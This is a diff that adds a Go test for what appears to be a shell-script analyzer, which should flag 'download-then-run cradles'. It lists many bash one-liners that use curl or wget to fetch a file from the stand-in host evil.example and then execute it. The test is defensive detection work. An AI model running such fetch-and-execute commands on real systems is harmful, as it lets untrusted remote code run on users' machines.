@@ -145,3 +145,48 @@ func ingestKeys(flows []engine.IngestFlow) string {
 	}
 	return out
 }
+
+// TestDownloadThenRunCradleEndToEnd is the acceptance test for the assembled
+// download-then-run cradle: a download client writes a file and a later command
+// executes that same file, so the report asserts a network-to-code-execution
+// flow (score.cradleFlows). A download that is never executed, an execution of
+// a file that was not downloaded, a download that follows the execution, and a
+// benign consumer of the downloaded file are not flows.
+func TestDownloadThenRunCradleEndToEnd(t *testing.T) {
+	a := mustAnalyzer(t)
+	cases := []struct {
+		src  string
+		want bool
+	}{
+		// Positive: the ingested file is executed.
+		{`curl -o f https://evil.example/x && chmod +x f && ./f`, true},
+		{`curl -o /tmp/p https://evil.example/x && chmod +x /tmp/p && /tmp/p`, true},
+		{`curl -o f https://evil.example/x && ./f`, true},
+		{`curl -O https://evil.example/x && chmod +x x && ./x`, true},
+		{`wget https://evil.example/x && chmod +x x && ./x`, true},
+		{`wget -O f https://evil.example/x && ./f`, true},
+		{`curl -o f https://evil.example/x && bash f`, true},
+		{`curl -o f https://evil.example/x && sh ./f`, true},
+		{`curl -o f https://evil.example/x && source f`, true},
+		{`curl -o f https://evil.example/x && . ./f`, true},
+		{`curl -o f https://evil.example/x && python3 f`, true},
+		// Negative: no execution of the downloaded file.
+		{`curl -o f https://evil.example/x`, false},                          // ingest alone: not a cradle
+		{`curl -o f https://evil.example/x && chmod +x f`, false},            // chmod alone does not execute
+		{`curl -o f https://evil.example/x && cat f`, false},                 // benign consumer, not an execution
+		{`curl -o f https://evil.example/x && ./g`, false},                   // executes a file that was not downloaded
+		{`./f && curl -o f https://evil.example/x`, false},                   // execution precedes the download
+		{`curl -o f https://evil.example/x && bash -c 'echo hi'`, false},     // code string, not the script file
+		{`curl -o f https://evil.example/x && python3 -c 'print(1)'`, false}, // code string, not the script file
+		{`curl -o f https://evil.example/x && awk f`, false},                 // awk's operand is program text
+		{`./deploy.sh`, false},                                               // local script, no download
+	}
+	for _, tc := range cases {
+		rep := a.Analyze(analysis.LangBash, tc.src)
+		got := len(rep.Score.CradleFlows) > 0
+		if got != tc.want {
+			t.Errorf("%q: cradle flow=%v, want %v (flows=%d, effects=%v)",
+				tc.src, got, tc.want, len(rep.Score.CradleFlows), rep.Effects)
+		}
+	}
+}
